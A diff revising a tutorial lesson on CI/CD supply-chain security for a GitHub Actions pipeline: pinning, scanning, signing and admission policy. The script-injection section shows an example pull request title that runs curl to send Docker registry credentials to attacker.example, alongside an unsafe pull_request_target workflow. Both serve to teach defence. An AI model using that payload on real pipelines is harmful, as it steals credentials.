@@ -2,7 +2,7 @@ export const reviewed = "2026-12";
 
 The order service's pipeline can push images to the registry, assume a cloud role that deploys to production, and commit to the configuration repository that Argo CD syncs. Whoever controls one step of that pipeline controls production. In March 2026 that stopped being hypothetical for many teams: according to Aqua Security's advisory GHSA-69fq-xp46-6x23, an attacker with stolen credentials force-pushed 76 of the 77 version tags of the `aquasecurity/trivy-action` GitHub Action to malicious commits that stole secrets from runners. Workflows referencing a tag such as `trivy-action@0.33.0` ran the attacker's code with no change in their own repository. Workflows that referenced a commit SHA did not.
 
-Your task is to harden the order service's pipeline, from job permissions to a signature the cluster checks before running anything. By the end you will have scanned the order service image and read the findings, and you will have a release workflow that attests and signs what it builds. Written against Trivy 0.77.0, cosign 3.1.6, `actions/attest` 4.2.2 and the SLSA specification 1.2 (December 2026).
+Your task is to harden the order service's pipeline, from job permissions to a signature the cluster checks before running anything. By the end you will have scanned the order service image and read the findings, and the `ci.yml` pipeline from earlier lessons will attest and sign what it builds. Written against Trivy 0.77.0, cosign 3.1.6, `actions/attest` 4.2.2 and the SLSA specification 1.2 (December 2026).
 
 ## Why the pipeline is a target
 
@@ -16,20 +16,20 @@ The SLSA specification (v1.2) names supply-chain threats from A to I, from the p
 | H and I: package selection, usage | The cluster runs an image nobody built from your repository | Signature or attestation check at admission | Admission controller |
 | Dependency threats (A to H, recursively) | A vulnerable or malicious library in the jar | Lock files, update tooling, dependency review, scanning | Pull requests and the pipeline |
 
-Every control above the admission row can be bypassed by someone who reaches the registry directly. Only a check at deploy time stops an artifact that never went through your pipeline.
+Someone who reaches the registry directly bypasses every control above the admission row. Only a check at deploy time stops an artifact that never went through your pipeline.
 
 ## Least privilege for every job
 
-Each job receives a `GITHUB_TOKEN` whose default permissions are a repository setting, and older repositories often grant write access to everything. Set `permissions: {}` at the top of every workflow and grant each job only what it uses. Then the other credentials:
+Each job receives a `GITHUB_TOKEN` whose default permissions are a repository setting, and older repositories often grant write access to everything. Set `permissions:` at the top of every workflow to `{}` (or `contents: read`, as `ci.yml` does) and grant each job only what it uses. Then the other credentials:
 
 - **OIDC over stored keys.** A job with `id-token: write` exchanges a GitHub-signed token for cloud credentials that expire with the job. Restrict the cloud role's trust policy to one repository and one environment, as shown in [continuous delivery](/learn/cicd/continuous-delivery).
 - **Environment-scoped secrets.** A secret stored on the `production` environment is readable only by jobs that name that environment, and only after its required reviewers approve.
-- **Protected workflow files.** A workflow file is code that runs with the repository's credentials. Require pull request review on `main` with a ruleset, and add a `CODEOWNERS` entry such as `/.github/ @acme/platform` so changes to workflows need a platform reviewer.
+- **Protected workflow files.** A workflow file is code that runs with the repository's credentials. Require review on `main` with a ruleset, and add a `CODEOWNERS` entry such as `/.github/ @acme/platform`.
 - **Narrow tokens for cross-repository writes.** The commit to the configuration repository in [GitOps with Argo CD](/learn/cicd/gitops-with-argo-cd) needs write access to that one repository: use a GitHub App installation or fine-grained token limited to it.
 
 ## Untrusted code in CI
 
-A pull request from a fork can change any file, including the build script. GitHub's defaults are safe: a workflow triggered by `pull_request` from a fork runs with a read-only `GITHUB_TOKEN` and no secrets. The two common ways to break that are `pull_request_target` and script injection.
+A pull request from a fork can change any file, including the build script. By default a workflow triggered by `pull_request` from a fork gets a read-only `GITHUB_TOKEN` and no secrets. The two common ways to break that are `pull_request_target` and script injection.
 
 **The `pull_request_target` trap.** This trigger runs in the context of the base branch, with secrets and a token that can write, so that it can label or comment on fork pull requests. Checking out the pull request's code in it hands those privileges to whoever opened the pull request. Unsafe:
 
@@ -46,7 +46,7 @@ jobs:
       - run: ./mvnw verify
 ```
 
-`./mvnw verify` runs the fork's `pom.xml`, and a Maven plugin can run any code. The safe form is plain `on: pull_request` for anything that builds or tests the contributor's code. If you need privileges afterwards, for example to post results, use a separate workflow triggered by `workflow_run` that reads the first run's output as data and never executes it.
+`./mvnw verify` runs the fork's `pom.xml`, and a Maven plugin can run any code. Build and test contributors' code under plain `on: pull_request`. If you need privileges afterwards, for example to post results, use a separate `workflow_run` workflow that reads the first run's output as data and never executes it.
 
 **Script injection.** `${{ }}` expressions are substituted into a `run` script as text before the shell sees it. A pull request title, branch name, issue body or commit message is attacker-controlled. Unsafe:
 
@@ -66,9 +66,9 @@ A title of `x"; curl -d @$HOME/.docker/config.json https://attacker.example; ech
 
 ## Pin actions and keep them current
 
-`uses: owner/action@v4` resolves a tag at run time, and a tag is a pointer the action's owner, or whoever steals their credentials, can move. A full commit SHA cannot be moved: `uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1`. GitHub's security guide recommends SHA pinning, and an organisation or repository policy can require it. GitHub also made workflow lockfiles generally available in October 2026: the `gh actions-lock` extension writes `.github/workflows/actions.lock`, recording the commit for every action including transitive ones, and GitHub's documentation says a lockfile supersedes SHA pinning for workflows that adopt it.
+`uses: owner/action@v4` resolves a tag at run time, and a tag is a pointer the action's owner, or whoever steals their credentials, can move. A full commit SHA cannot be moved: `uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1`. An organisation or repository policy can require SHA pinning. GitHub's secure use reference now goes further and recommends a workflow dependency lockfile: the `gh actions-lock` CLI extension writes `.github/workflows/actions.lock`, recording the commit for every action including transitive ones, and the reference says a lockfile supersedes SHA pinning for repositories that adopt it.
 
-Pinning without updating freezes your bugs and vulnerabilities in place, so let Dependabot propose updates. It understands SHA pins with a version comment and updates both. In `.github/dependabot.yml`:
+Pinning without updating freezes bugs and vulnerabilities in place, so let Dependabot propose updates; it updates a SHA pin and its version comment together. In `.github/dependabot.yml`:
 
 ```yaml
 version: 2
@@ -94,11 +94,11 @@ The same file covers Maven and the Dockerfile's base images; grouping turns a we
 
 ## Dependencies, scanning and leaked secrets
 
-Most code in the image is not yours: the JRE, Ubuntu packages and Spring Boot's dependencies. Four controls work together.
+Most code in the image is not yours: the JRE, Ubuntu packages and Spring Boot's dependencies. Four controls work together:
 
-1. **Lock versions.** Maven resolves the versions written in `pom.xml` and in the Spring Boot BOM it imports, so a build is repeatable as long as nobody uses version ranges. Gradle needs dependency locking switched on to get the same guarantee.
-2. **Update automatically.** The Dependabot file above opens a pull request for each new version, and your tests decide whether it merges.
-3. **Review new dependencies.** `actions/dependency-review-action` compares the dependency manifests in a pull request with the base branch and fails if the change adds a package with a known vulnerability at or above a severity you choose. It is available for public repositories, and for private ones with GitHub Advanced Security. In `.github/workflows/dependency-review.yml`:
+1. **Lock versions.** Maven resolves the versions in `pom.xml` and the Spring Boot BOM, so a build is repeatable as long as nobody uses version ranges. Gradle needs dependency locking switched on.
+2. **Update automatically** with the Dependabot file above; your tests decide whether each update merges.
+3. **Review new dependencies.** `actions/dependency-review-action` compares the dependency manifests in a pull request with the base branch and fails if the change adds a package with a known vulnerability at or above a severity you choose. It is available for public repositories, and for private ones with GitHub Code Security. In `.github/workflows/dependency-review.yml`:
 
 ```yaml
 name: dependency-review
@@ -123,58 +123,39 @@ jobs:
 
 4. **Scan what you ship.** A software composition scan of the built image finds vulnerable packages in all three layers, including ones no manifest in your repository mentions. The hands-on runs Trivy against the order service image.
 
-Leaked credentials are the other half. GitHub secret scanning runs free on public repositories across the full Git history; private organisation repositories need GitHub Secret Protection. Push protection rejects a push containing a recognised secret before it lands; enable it per repository or organisation. A secret that reached Git must be rotated, because deleting the commit does not remove it from clones. [Secrets and encryption](/learn/security/secrets-and-encryption) covers storage and rotation.
+Leaked credentials are the other half. GitHub secret scanning is free on public repositories across the full history; private organisation repositories need GitHub Secret Protection. Push protection rejects a push containing a recognised secret before it lands. A secret that reached Git must be rotated, because deleting the commit does not remove it from clones. [Secrets and encryption](/learn/security/secrets-and-encryption) covers storage and rotation.
 
 ## SBOMs, provenance and signatures
 
 Three documents travel with a trustworthy image.
 
-- A **software bill of materials** (SBOM) lists every component in the image with its version, in CycloneDX or SPDX format. When the next critical vulnerability is announced, you search SBOMs instead of rescanning every image.
-- **Build provenance** is a signed statement of how the image was built: which repository, commit, workflow and trigger. GitHub's artifact attestations (`actions/attest`) generate SLSA provenance signed with a short-lived certificate tied to the workflow's OIDC identity. GitHub's documentation says this alone provides SLSA v1.0 Build Level 2 (provenance generated and signed by a hosted build platform), and that building in a reusable workflow, which isolates the build from the calling workflow, is the route to Build Level 3 (hardened builds). Public repositories record attestations in Sigstore's public transparency log; private and internal repositories need GitHub Enterprise Cloud and use GitHub's own Sigstore instance.
-- A **signature** says that a specific identity vouches for a specific digest. Sigstore's cosign signs keyless: in a workflow it obtains a short-lived certificate for the workflow's identity from Sigstore's certificate authority, signs the digest, and records the signature in a public transparency log. No private key exists to steal.
+- A **software bill of materials** (SBOM) lists every component in the image with its version, in CycloneDX or SPDX format. When the next critical vulnerability is announced, you search SBOMs instead of rescanning images.
+- **Build provenance** is a signed statement of how the image was built: repository, commit, workflow and trigger. GitHub's artifact attestations (`actions/attest`) generate SLSA provenance signed with a short-lived certificate tied to the workflow's OIDC identity. GitHub's documentation says this alone gives SLSA v1.0 Build Level 2, and that building in a reusable workflow, isolated from the caller, is the route to Build Level 3. Public repositories record attestations in Sigstore's public transparency log; private ones need GitHub Enterprise Cloud and use GitHub's own Sigstore instance.
+- A **signature** says that a specific identity vouches for a specific digest. Sigstore's cosign signs keyless: it obtains a short-lived certificate for the workflow's identity, signs the digest and records the signature in a public transparency log. No private key exists to steal.
 
-The release workflow does all three after the build. In `.github/workflows/release.yml`:
+The `image` job of `ci.yml` from [GitHub Actions in practice](/learn/cicd/github-actions) produces all three right after its push, so nothing is built twice. Widen its permissions and add two variables; the top of the job becomes:
 
 ```yaml
-name: release
-
-on:
-  push:
-    branches: [main]
-
-permissions: {}
-
-jobs:
-  release:
+  image:
+    name: Build and push image
+    needs: build
+    if: github.event_name == 'push'
     runs-on: ubuntu-24.04
+    timeout-minutes: 15
     permissions:
       contents: read
       packages: write
       id-token: write
       attestations: write
       artifact-metadata: write
+    outputs:
+      digest: ${{ steps.push.outputs.digest }}
     env:
       IMAGE: ghcr.io/${{ github.repository }}
       TRIVY: aquasec/trivy:0.77.0@sha256:6c905f47039ccead7e05e9c452b9a880e02d5a410d7eb6b70fa71fd9f7f54a36
-    steps:
-      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
-        with:
-          persist-credentials: false
-      - uses: docker/login-action@8aa5831fb8d48d8f76594c7ddde61ae58019f550 # v4.8.0
-        with:
-          registry: ghcr.io
-          username: ${{ github.actor }}
-          password: ${{ secrets.GITHUB_TOKEN }}
-      - uses: docker/setup-buildx-action@f87e5991a6d7451dcb8d9637bfbc97413f497069 # v4.4.1
-      - id: push
-        uses: docker/build-push-action@c3c9e263c25d99ce0380d002d59b67737d91b0dc # v7.4.0
-        with:
-          context: .
-          push: true
-          tags: ${{ env.IMAGE }}:${{ github.sha }}
 ```
 
-`id-token: write` lets the attest action and cosign obtain signing certificates; `attestations: write` lets the job store attestations on the repository; the `actions/attest` README also asks for `artifact-metadata: write`. `persist-credentials: false` stops checkout from leaving the token in `.git/config` for later steps. Trivy runs from its container image pinned by digest, not from an action, which removes one third-party action from the job. The remaining steps, in the same file:
+`id-token: write` lets the attest action and cosign obtain signing certificates, `attestations: write` lets the job store attestations, and the `actions/attest` README also asks for `artifact-metadata: write`. `IMAGE` assumes a lowercase owner, as that lesson's hands-on does. Trivy runs from its container image pinned by digest, not from an action, which keeps one third-party action out of a job that can now sign. Append these steps after the job's `Record the digest` step:
 
 ```yaml
       - name: Scan and generate an SBOM
@@ -202,14 +183,14 @@ jobs:
           DIGEST: ${{ steps.push.outputs.digest }}
 ```
 
-The scan writes a CycloneDX SBOM of the pushed image, then fails the job on any fixable critical vulnerability. `actions/attest` with only a subject generates SLSA build provenance; with `sbom-path` it attests the SBOM instead. Both are pushed to the registry next to the image. `cosign sign --yes` signs the digest, never a tag, and `--yes` accepts the prompt about publishing to the transparency log. A digest that fails the scan is in the registry but carries no provenance or signature, so the admission policy below refuses it.
+The scan writes a CycloneDX SBOM of the pushed image, then fails the job on any fixable critical vulnerability. `actions/attest` with only a subject generates SLSA build provenance; with `sbom-path` it attests the SBOM. Both are pushed to the registry next to the image. `cosign sign --yes` signs the digest, never a tag, and `--yes` accepts the prompt about publishing to the transparency log. A digest that fails the scan is in the registry but carries no provenance or signature, so the admission policy below refuses it. Deploy jobs downstream never see it either, because a failed `image` job stops everything that `needs` it.
 
 <ArchDiagram
   title="Where a tampered artifact is stopped"
   nodes={[
     { id: "dev", label: "Developer", kind: "client", col: 1, row: 2 },
     { id: "git", label: "GitHub repository", kind: "storage", col: 2, row: 2, note: "rulesets, review" },
-    { id: "ci", label: "Release workflow", kind: "worker", col: 3, row: 2, note: "pinned actions" },
+    { id: "ci", label: "ci.yml image job", kind: "worker", col: 3, row: 2, note: "pinned actions" },
     { id: "sigstore", label: "Sigstore", kind: "external", col: 3, row: 1, note: "certs, log" },
     { id: "registry", label: "GHCR", kind: "storage", col: 4, row: 2, note: "image, sig, SBOM" },
     { id: "attacker", label: "Stolen registry token", kind: "client", col: 4, row: 3 },
@@ -226,8 +207,8 @@ The scan writes a CycloneDX SBOM of the pushed image, then fails the job on any 
     { from: "admission", to: "pods", label: "admit" },
   ]}
   steps={[
-    { title: "Trusted release", text: "A reviewed merge triggers the release workflow. It pushes the image, attests provenance and signs the digest with a certificate for its own workflow identity. Admission verifies the signature and the pods start.", path: ["dev", "git", "ci", "sigstore", "ci", "registry", "admission", "pods"] },
-    { title: "Tampered image", text: "An attacker with a registry token pushes a backdoored image under the expected name. It has no signature from the release workflow's identity, so the admission policy rejects the pod.", path: ["attacker", "registry", "admission"] },
+    { title: "Trusted release", text: "A reviewed merge triggers ci.yml. The image job pushes the image, attests provenance and signs the digest with a certificate for the workflow's identity. Admission verifies the signature and the pods start.", path: ["dev", "git", "ci", "sigstore", "ci", "registry", "admission", "pods"] },
+    { title: "Tampered image", text: "An attacker with a registry token pushes a backdoored image under the expected name. It has no signature from the workflow's identity on main, so the admission policy rejects the pod.", path: ["attacker", "registry", "admission"] },
     { title: "Edited workflow", text: "A pull request changes the workflow to skip the scan. Without a code owner's review it cannot merge, so it never runs on main and never gets a certificate for main's identity.", path: ["dev", "git"] },
   ]}
   caption="Controls in the repository and the workflow decide what gets signed. The admission check is what makes an unsigned image useless."
@@ -245,7 +226,7 @@ The cluster should not rely on anyone remembering. The Sigstore policy-controlle
 apiVersion: policy.sigstore.dev/v1beta1
 kind: ClusterImagePolicy
 metadata:
-  name: orders-signed-by-release-workflow
+  name: orders-signed-by-ci
 spec:
   images:
     - glob: "ghcr.io/acme/orders**"
@@ -254,16 +235,16 @@ spec:
         url: https://fulcio.sigstore.dev
         identities:
           - issuer: https://token.actions.githubusercontent.com
-            subject: https://github.com/acme/orders/.github/workflows/release.yml@refs/heads/main
+            subject: https://github.com/acme/orders/.github/workflows/ci.yml@refs/heads/main
       ctlog:
         url: https://rekor.sigstore.dev
 ```
 
-The subject is the certificate identity GitHub Actions gets from Sigstore: the workflow file and the ref it ran on. The same workflow on a feature branch has a different subject and fails the policy. [Image security and registries](/learn/containers/image-security-and-registries) covers registry-side controls such as immutable tags and retention.
+The subject is the certificate identity GitHub Actions gets from Sigstore: the workflow file and the ref it ran on. The same workflow on a feature branch has a different subject and fails the policy, and so does a release-tag build (`@refs/tags/v1.0.0`); that is deliberate here, because production is promoted by the digest built on `main`. [Image security and registries](/learn/containers/image-security-and-registries) covers registry-side controls such as immutable tags and retention.
 
 ## Hands-on
 
-Part one runs entirely on your machine with Docker. You need the order service from [REST controllers](/learn/spring-core/rest-controllers) and the `Dockerfile` from the [continuous delivery hands-on](/learn/cicd/continuous-delivery). Part two needs a free public GitHub repository.
+Part one runs entirely on your machine with Docker. You need the order service from [REST controllers](/learn/spring-core/rest-controllers) and the `Dockerfile` from [GitHub Actions in practice](/learn/cicd/github-actions). Part two needs a free public GitHub repository.
 
 1. Verify the scanner before you trust it. Trivy's images are signed by its own release workflows, and cosign runs from its official image:
 
@@ -284,6 +265,7 @@ The following checks were performed on each of these signatures:
 2. Build the image and save it to an archive. Scanning the archive means the scanner never needs the Docker socket, which would give its container control of your Docker daemon:
 
 ```bash
+./mvnw -B -q package
 docker build -t orders:1.0.0 .
 docker save orders:1.0.0 -o orders.tar
 ```
@@ -294,7 +276,7 @@ docker save orders:1.0.0 -o orders.tar
 docker run --rm -v "$PWD":/work -v trivy-cache:/root/.cache/ aquasec/trivy:0.77.0 image --input /work/orders.tar --severity HIGH,CRITICAL
 ```
 
-Trivy scans three targets: the Ubuntu packages in the base image, the Spring Boot jar (it reads the libraries nested inside it), and a Go binary that ships in the base image. On the day this lesson was written the summary was clean:
+Trivy scans three targets: the base image's Ubuntu packages, the libraries nested in the Spring Boot jar, and a Go binary in the base image. On the day this lesson was written the summary was clean:
 
 ```text
 Report Summary
@@ -318,7 +300,7 @@ Your numbers will differ: the databases change daily, and so does the base image
 docker run --rm -v "$PWD":/work -v trivy-cache:/root/.cache/ aquasec/trivy:0.77.0 image --input /work/orders.tar --scanners vuln --severity MEDIUM --ignore-unfixed
 ```
 
-The same image reported 48 fixable medium findings, all in Ubuntu packages such as `bsdutils`, with a `Fixed Version` newer than the `Installed Version`, plus one in the Go standard library of `usr/bin/pebble`, and none in the jar. The common pattern: the Java dependencies are current because Spring Boot 4.2.0 is, and the base image is behind. Rebuild with `docker build --pull`, and let Dependabot's `docker` entry keep the tag moving.
+The same image reported 48 fixable medium findings in Ubuntu packages such as `bsdutils`, one in the Go standard library of `usr/bin/pebble`, and none in the jar. That is the common pattern: the Java dependencies are as current as Spring Boot 4.2.0, and the base image lags. Rebuild with `docker build --pull`, and let Dependabot's `docker` entry keep the tag moving.
 
 5. Generate an SBOM and scan it. Scanning the SBOM later, without the image, is how you answer "are we affected?" for an old release:
 
@@ -330,28 +312,26 @@ echo $?
 
 The SBOM is CycloneDX 1.7 JSON; for this image it listed 154 components, 35 of them Maven libraries such as `spring-webmvc` 7.1.0 and `tomcat-embed-core` 11.0.27. `echo $?` prints `0`; a fixable critical finding would make it `1` and fail the release job.
 
-6. On GitHub, in a public repository holding the order service and its `Dockerfile`, add `.github/dependabot.yml`, `.github/workflows/dependency-review.yml` and `.github/workflows/release.yml` from this lesson, and push to `main`. In **Settings**, under **Advanced Security** (named **Code security** on some accounts), confirm secret scanning and push protection are enabled. When the release run finishes, the repository's **Attestations** page lists two attestations for the image digest, a provenance one and an SBOM one.
+6. In the public `orders` repository from the GitHub Actions hands-on, add `.github/dependabot.yml` and `.github/workflows/dependency-review.yml`, make this lesson's changes to the `image` job in `ci.yml`, and push to `main`. In **Settings**, under **Advanced Security** (named **Code security** on some accounts), confirm secret scanning and push protection are enabled. When the run finishes, the repository's **Attestations** page lists two attestations for the image digest, a provenance one and an SBOM one.
 
-7. Verify from your machine, with the GitHub CLI and cosign, using the digest from the run's build step and your own owner and repository names:
+7. Verify from your machine, with the GitHub CLI and cosign, using the digest from the run's summary and your own owner name:
 
 ```bash
-gh attestation verify oci://ghcr.io/OWNER/REPO@sha256:<digest> -R OWNER/REPO
-docker run --rm ghcr.io/sigstore/cosign/cosign:v3.1.6 verify ghcr.io/OWNER/REPO@sha256:<digest> --certificate-identity https://github.com/OWNER/REPO/.github/workflows/release.yml@refs/heads/main --certificate-oidc-issuer https://token.actions.githubusercontent.com
+gh attestation verify oci://ghcr.io/OWNER/orders@sha256:<digest> -R OWNER/orders
+docker run --rm ghcr.io/sigstore/cosign/cosign:v3.1.6 verify ghcr.io/OWNER/orders@sha256:<digest> --certificate-identity https://github.com/OWNER/orders/.github/workflows/ci.yml@refs/heads/main --certificate-oidc-issuer https://token.actions.githubusercontent.com
 ```
 
 `gh attestation verify` reports that the attestation verified and names the workflow that produced it. cosign prints the same three checks you saw in step 1, this time for your image and your workflow's identity. With another branch in the identity, verification fails.
 
 ## Common mistakes
 
-**Pinning by tag and calling it pinned.** Symptom: `uses: some/action@v2.1.0` in every workflow, and an advisory that the tag was moved. A version tag is a mutable pointer. Fix: full commit SHAs with a version comment, or a workflow lockfile, and Dependabot to move them.
+**Pinning by tag and calling it pinned.** Symptom: `uses: some/action@v2.1.0` in every workflow, and an advisory that the tag was moved. Fix: full commit SHAs with a version comment, or a workflow lockfile, and Dependabot to move them.
 
 **Running a fork's code under `pull_request_target`.** Symptom: a workflow with `pull_request_target` and `ref: ${{ github.event.pull_request.head.sha }}` in its checkout step, which CodeQL and OpenSSF Scorecard report as a dangerous workflow. Fix: build and test in `on: pull_request`; keep privileged follow-up in a `workflow_run` job that never executes the contributor's files.
 
 **Untrusted fields inside `run`.** Symptom: actionlint reports `"github.event.pull_request.title" is potentially untrusted. avoid using it directly in inline scripts`. Fix: move the value into `env` and reference the shell variable.
 
-**Mounting the Docker socket into the scanner.** Symptom: a scan command with `-v /var/run/docker.sock:/var/run/docker.sock`, which gives the scanner container root-equivalent control of the host's Docker daemon. Fix: `docker save` the image and scan the archive with `--input`, or scan the image in the registry.
-
-**Signing a tag.** Symptom: `cosign sign ghcr.io/acme/orders:1.4.2` prints `WARNING: Image reference ghcr.io/acme/orders:1.4.2 uses a tag, not a digest, to identify the image to sign.`, and the signature covers whatever the tag pointed at in that moment. Fix: sign `image@sha256:...` from the build step's `digest` output.
+**Signing a tag.** Symptom: `cosign sign ghcr.io/acme/orders:1.0.0` prints `WARNING: Image reference ghcr.io/acme/orders:1.0.0 uses a tag, not a digest, to identify the image to sign.`, and the signature covers whatever the tag pointed at in that moment. Fix: sign `image@sha256:...` from the build step's `digest` output.
 
 **A failing scan that everyone learns to ignore.** Symptom: the pipeline fails on hundreds of low and medium findings, so someone sets `continue-on-error: true` and nothing ever fails again. Fix: gate on critical findings that have a fix, record accepted risks in `.trivyignore` with a reason, and track the rest outside the pipeline.
 
@@ -359,7 +339,7 @@ docker run --rm ghcr.io/sigstore/cosign/cosign:v3.1.6 verify ghcr.io/OWNER/REPO@
 
 ## Checklist
 
-- [ ] Every workflow starts with `permissions: {}` and grants per job.
+- [ ] Every workflow sets `permissions: {}` or `contents: read` at the top and widens per job.
 - [ ] Cloud access uses OIDC, and no long-lived cloud key is stored as a secret.
 - [ ] Production secrets live on the `production` environment behind required reviewers.
 - [ ] `main` requires review, and `.github/` has code owners.
@@ -368,14 +348,14 @@ docker run --rm ghcr.io/sigstore/cosign/cosign:v3.1.6 verify ghcr.io/OWNER/REPO@
 - [ ] Dependency review runs on pull requests, and the image scan fails the release on fixable critical findings.
 - [ ] Secret scanning and push protection are on.
 - [ ] Each release image has an SBOM, a provenance attestation and a keyless signature on its digest.
-- [ ] An admission policy in enforce mode rejects images not signed by the release workflow on `main`.
+- [ ] An admission policy in enforce mode rejects images not signed by `ci.yml` on `main`.
 
 ## Check yourself
 
 <Quiz
   questions={[
     {
-      q: "A workflow uses aquasecurity/trivy-action@0.33.0. On the morning of March 20, 2026, it runs without any change to your repository. Based on the advisory, what should you assume?",
+      q: "A workflow uses aquasecurity/trivy-action@0.33.0. At 03:00 UTC on March 20, 2026, it runs without any change to your repository. Based on the advisory, what should you assume?",
       options: [
         "Nothing, because your repository did not change",
         "Every secret the job could read may have been stolen, and must be rotated",
@@ -400,15 +380,15 @@ docker run --rm ghcr.io/sigstore/cosign/cosign:v3.1.6 verify ghcr.io/OWNER/REPO@
       q: "An attacker steals a token that can push to ghcr.io/acme/orders and pushes a backdoored image under the expected tag. The cluster runs the Sigstore policy-controller with this lesson's policy, in enforce mode, on the orders namespace. What happens when a pod with that image is created?",
       options: [
         "It runs, because the image name matches the glob",
-        "It is rejected, because no signature on that digest has the release workflow's identity on main",
+        "It is rejected, because no signature on that digest has the identity of ci.yml on main",
         "It runs, because the registry accepted the push with valid credentials",
         "It is rejected only if Trivy finds a vulnerability",
       ],
       answer: 1,
-      why: "The policy requires a Sigstore signature whose certificate subject is the release workflow on refs/heads/main. The attacker can push bytes but cannot obtain that certificate. The glob only selects which images the policy applies to.",
+      why: "The policy requires a Sigstore signature whose certificate subject is ci.yml on refs/heads/main. The attacker can push bytes but cannot obtain that certificate. The glob only selects which images the policy applies to.",
     },
     {
-      q: "Your team wants SLSA Build Level 3 for the order service image. You already call actions/attest in the release job. What is the next step GitHub's documentation describes?",
+      q: "Your team wants SLSA Build Level 3 for the order service image. You already call actions/attest in the image job. What is the next step GitHub's documentation describes?",
       options: [
         "Add a second attestation with the SBOM",
         "Sign the image with cosign as well",
